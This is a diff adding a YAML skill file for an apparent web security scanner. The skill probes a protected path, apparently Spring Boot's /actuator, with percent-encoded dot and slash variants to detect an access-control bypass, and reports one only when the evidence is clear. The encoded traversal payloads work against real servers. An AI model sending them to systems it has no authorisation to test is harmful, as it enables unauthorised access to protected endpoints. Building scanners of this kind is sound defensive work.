@@ -1,0 +1,53 @@
+# A skill that runs: byp-actuator-dot-encode, produced by the skill compiler.
+#
+# Verdict needs the /actuator baseline blocked (4xx) and a variant returning the protected content, both quoted. Encoded-dot shapes depend on server decode order; refuses to claim a bypass when the variant merely 404s.
+name: byp-actuator-dot-encode
+version: 1
+domain: web
+description: Probes /actuator (Spring Boot Actuator) with percent-encoded dot and slash sequences for
+  servers that decode once before routing (nginx alias off-by-slash, single-decode routers).
+inputs:
+- name: target
+  kind: url
+  required: true
+  help: the site root, for example https://host
+- name: path
+  kind: path
+  required: false
+  default: ''
+  help: the path the server refuses, for example /admin
+steps:
+- id: baseline
+  tool: http
+  args:
+    url: '{target}{path}'
+- id: v1
+  tool: http
+  args:
+    url: '{target}{path}%2e%2e/'
+- id: v2
+  tool: http
+  args:
+    url: '{target}{path}..%2f'
+- id: v3
+  tool: http
+  args:
+    url: '{target}{path}%2e%2e%2f'
+- id: v4
+  tool: http
+  args:
+    url: '{target}{path}%2f'
+proof:
+  kind: records
+  record_kind: http
+  min: 2
+allowed_tools:
+- http
+rule:
+  kind: status_bypass
+  baseline: baseline
+  check_id: web-byp-actuator-dot-encode
+  severity: medium
+notes: Verdict needs the /actuator baseline blocked (4xx) and a variant returning the protected content,
+  both quoted. Encoded-dot shapes depend on server decode order; refuses to claim a bypass when the variant
+  merely 404s.
